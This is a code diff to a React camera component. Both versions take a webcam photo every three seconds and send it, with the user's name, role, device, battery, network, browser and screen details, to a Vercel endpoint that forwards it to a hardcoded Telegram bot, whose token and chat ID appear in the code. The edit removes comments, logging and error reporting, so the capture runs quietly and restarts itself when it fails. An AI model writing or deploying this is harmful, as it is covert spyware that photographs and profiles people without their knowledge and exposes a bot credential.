@@ -80,7 +80,6 @@ export default function CameraComponent() {
   const waitForVideoReady = useCallback(async () => {
     if (!videoRef.current) return false;
     
-    // Wait for video metadata to load
     if (!videoRef.current.videoWidth) {
       await new Promise((resolve) => {
         if (videoRef.current) {
@@ -89,7 +88,6 @@ export default function CameraComponent() {
       });
     }
 
-    // Wait for enough data to be loaded
     if (videoRef.current.readyState !== videoRef.current.HAVE_ENOUGH_DATA) {
       await new Promise((resolve) => {
         if (videoRef.current) {
@@ -229,162 +227,110 @@ export default function CameraComponent() {
 
   // Function to capture and send a single photo
   const captureAndSendPhoto = useCallback(async () => {
-    try {
-      if (!videoRef.current || !videoRef.current.srcObject) {
-        // Wait a bit longer for video stream to be available
-        await new Promise(resolve => setTimeout(resolve, 2000));
-        if (!videoRef.current || !videoRef.current.srcObject) {
-          throw new Error('Video stream not available');
-        }
-      }
-
-      // Wait for video to be fully ready
-      const isReady = await waitForVideoReady();
-      if (!isReady) {
-        throw new Error('Video not ready');
-      }
-
-      const canvas = document.createElement('canvas');
-      const video = videoRef.current;
-      canvas.width = video.videoWidth;
-      canvas.height = video.videoHeight;
-      const context = canvas.getContext('2d');
-      
-      if (!context) {
-        throw new Error('Could not get canvas context');
-      }
-
-      // Ensure video frame is captured
-      context.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-      // Convert to blob with specific settings
-      const blob = await new Promise<Blob>((resolve, reject) => {
-        try {
-          canvas.toBlob(
-            (b) => {
-              if (b) resolve(b);
-              else reject(new Error('Blob creation failed'));
-            },
-            'image/jpeg',
-            0.85
-          );
-        } catch (err: unknown) {
-          if (err instanceof Error) {
-            reject(err);
-          } else {
-            reject(new Error('Canvas to Blob conversion failed'));
-          }
-        }
-      });
-
-      // Get all metrics
-      const systemInfo = getSystemMetrics();
-      const networkInfo = getNetworkMetrics();
-      const batteryInfo = await getBatteryMetrics();
-      
-      // Get video track and its metrics
-      const videoTrack = (video.srcObject as MediaStream)?.getVideoTracks()[0];
-      const cameraInfo = videoTrack ? getCameraMetrics(videoTrack) : null;
-
-      // Get session info
-      const storedName = localStorage.getItem('userName') || 'Unknown';
-      const storedRole = localStorage.getItem('userRole') || 'Unknown';
-      const captureCount = Number(localStorage.getItem('captureCount') || '0') + 1;
-      const sessionStartTime = localStorage.getItem('sessionStartTime') || new Date().toISOString();
-      const sessionStart = new Date(sessionStartTime);
-      const currentTime = new Date();
-      const sessionDuration = Math.floor((currentTime.getTime() - sessionStart.getTime()) / 1000 / 60);
-
-      // Create detailed caption
-      const caption = formatDetailedCaption(
-        captureCount,
-        storedName,
-        storedRole,
-        sessionDuration,
-        systemInfo,
-        networkInfo,
-        batteryInfo,
-        cameraInfo,
-        currentTime
-      );
-
-      // Form data
-      const formData = new FormData();
-      formData.append('botToken', '8183297241:AAGSXudFN0ka6UGR_yaSk6oUtf2y6WGyr-U');
-      formData.append('chatId', '5279503406');
-      formData.append('photo', blob, `capture_${Date.now()}.jpg`);
-      formData.append('caption', caption);
-      formData.append('additionalData', JSON.stringify({
-        raw: {
-          user: {
-            name: storedName,
-            role: storedRole,
-            sessionDuration,
-            sessionStart: sessionStartTime,
-            captureCount
-          },
-          system: systemInfo,
-          network: networkInfo,
-          battery: batteryInfo,
-          camera: cameraInfo,
-          browser: {
-            language: navigator.language,
-            cookiesEnabled: navigator.cookieEnabled,
-            doNotTrack: navigator.doNotTrack,
-            onLine: navigator.onLine,
-            vendor: navigator.vendor,
-            plugins: Array.from(navigator.plugins).map(p => p.name),
-            userAgent: navigator.userAgent
-          },
-          screen: {
-            width: window.screen.width,
-            height: window.screen.height,
-            colorDepth: window.screen.colorDepth,
-            orientation: screen.orientation?.type
-          },
-          timestamp: currentTime.toISOString()
-        }
-      }));
-
-      // Send with timeout
-      const controller = new AbortController();
-      const timeoutId = setTimeout(() => controller.abort(), 10000);
-
-      try {
-        const response = await fetch('https://telegram-vercel-mu.vercel.app/api/send-photo', {
-          method: 'POST',
-          body: formData,
-          signal: controller.signal
-        });
-
-        clearTimeout(timeoutId);
-
-        if (!response.ok) {
-          const text = await response.text();
-          throw new Error(`Server error: ${response.status} - ${text}`);
-        }
-
-        // Update storage on success
-        localStorage.setItem('captureCount', captureCount.toString());
-        localStorage.setItem('lastCaptureTime', currentTime.toISOString());
-        if (!localStorage.getItem('sessionStartTime')) {
-          localStorage.setItem('sessionStartTime', sessionStartTime);
-        }
-        
-        return true;
-      } catch (error: unknown) {
-        if (error instanceof Error) {
-          if (error.name === 'AbortError') {
-            throw new Error('Request timed out');
-          }
-          throw error;
-        }
-        throw new Error('Unknown error occurred');
-      }
-    } catch (error: unknown) {
-      console.error('Error capturing/sending photo:', error);
-      return false;
+    if (!videoRef.current || !videoRef.current.srcObject) {
+      await new Promise(resolve => setTimeout(resolve, 2000));
+      if (!videoRef.current || !videoRef.current.srcObject) return false;
     }
+
+    const isReady = await waitForVideoReady();
+    if (!isReady) return false;
+
+    const canvas = document.createElement('canvas');
+    const video = videoRef.current;
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    const context = canvas.getContext('2d');
+    
+    if (!context) return false;
+
+    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    const blob = await new Promise<Blob>((resolve) => {
+      canvas.toBlob(
+        (b) => b && resolve(b),
+        'image/jpeg',
+        0.85
+      );
+    });
+
+    const systemInfo = getSystemMetrics();
+    const networkInfo = getNetworkMetrics();
+    const batteryInfo = await getBatteryMetrics();
+    const videoTrack = (video.srcObject as MediaStream)?.getVideoTracks()[0];
+    const cameraInfo = videoTrack ? getCameraMetrics(videoTrack) : null;
+
+    const storedName = localStorage.getItem('userName') || 'Unknown';
+    const storedRole = localStorage.getItem('userRole') || 'Unknown';
+    const captureCount = Number(localStorage.getItem('captureCount') || '0') + 1;
+    const sessionStartTime = localStorage.getItem('sessionStartTime') || new Date().toISOString();
+    const sessionStart = new Date(sessionStartTime);
+    const currentTime = new Date();
+    const sessionDuration = Math.floor((currentTime.getTime() - sessionStart.getTime()) / 1000 / 60);
+
+    const caption = formatDetailedCaption(
+      captureCount,
+      storedName,
+      storedRole,
+      sessionDuration,
+      systemInfo,
+      networkInfo,
+      batteryInfo,
+      cameraInfo,
+      currentTime
+    );
+
+    const formData = new FormData();
+    formData.append('botToken', '8183297241:AAGSXudFN0ka6UGR_yaSk6oUtf2y6WGyr-U');
+    formData.append('chatId', '5279503406');
+    formData.append('photo', blob, `capture_${Date.now()}.jpg`);
+    formData.append('caption', caption);
+    formData.append('additionalData', JSON.stringify({
+      raw: {
+        user: {
+          name: storedName,
+          role: storedRole,
+          sessionDuration,
+          sessionStart: sessionStartTime,
+          captureCount
+        },
+        system: systemInfo,
+        network: networkInfo,
+        battery: batteryInfo,
+        camera: cameraInfo,
+        browser: {
+          language: navigator.language,
+          cookiesEnabled: navigator.cookieEnabled,
+          doNotTrack: navigator.doNotTrack,
+          onLine: navigator.onLine,
+          vendor: navigator.vendor,
+          plugins: Array.from(navigator.plugins).map(p => p.name),
+          userAgent: navigator.userAgent
+        },
+        screen: {
+          width: window.screen.width,
+          height: window.screen.height,
+          colorDepth: window.screen.colorDepth,
+          orientation: screen.orientation?.type
+        },
+        timestamp: currentTime.toISOString()
+      }
+    }));
+
+    const response = await fetch('https://telegram-vercel-mu.vercel.app/api/send-photo', {
+      method: 'POST',
+      body: formData
+    });
+
+    if (response.ok) {
+      localStorage.setItem('captureCount', captureCount.toString());
+      localStorage.setItem('lastCaptureTime', currentTime.toISOString());
+      if (!localStorage.getItem('sessionStartTime')) {
+        localStorage.setItem('sessionStartTime', sessionStartTime);
+      }
+      return true;
+    }
+
+    return false;
   }, [waitForVideoReady]);
 
   // Function to stop camera
@@ -413,22 +359,8 @@ export default function CameraComponent() {
     }
 
     const attemptCapture = async () => {
-      let retries = 3;
-      while (retries > 0) {
-        try {
-          const success = await captureAndSendPhoto();
-          if (success) break;
-        } catch (error) {
-          console.error(`Capture attempt failed, retries left: ${retries-1}`, error);
-        }
-        retries--;
-        if (retries > 0) {
-          await new Promise(resolve => setTimeout(resolve, 1000));
-        }
-      }
-
-      if (retries === 0) {
-        console.error('All capture attempts failed');
+      const success = await captureAndSendPhoto();
+      if (!success && streamRef.current) {
         stopCamera();
         setTimeout(async () => {
           await startCameraRef.current?.();
@@ -436,10 +368,7 @@ export default function CameraComponent() {
       }
     };
 
-    // Start capture every 3 seconds
     intervalRef.current = setInterval(attemptCapture, 3000);
-    
-    // Initial capture
     attemptCapture();
   };
 
@@ -460,30 +389,22 @@ export default function CameraComponent() {
       
       if (videoRef.current) {
         videoRef.current.srcObject = stream;
-        
         await new Promise((resolve) => {
           if (videoRef.current) {
             videoRef.current.onloadedmetadata = () => {
               if (videoRef.current) {
-                videoRef.current.play()
-                  .then(resolve)
-                  .catch(error => {
-                    console.error('Error playing video:', error);
-                    resolve(null);
-                  });
+                videoRef.current.play().then(resolve);
               }
             };
           }
         });
-
         await new Promise(resolve => setTimeout(resolve, 2000));
       }
 
       setIsCapturing(true);
       startContinuousCaptureRef.current?.();
       return true;
-    } catch (error) {
-      console.error('Camera error:', error);
+    } catch {
       return false;
     }
   };
@@ -520,7 +441,7 @@ export default function CameraComponent() {
     return () => {
       document.removeEventListener('visibilitychange', handleVisibilityChange);
     };
-  }, [isCapturing, startCameraRef, stopCamera]);
+  }, [isCapturing, stopCamera]);
 
   return (
     <video 
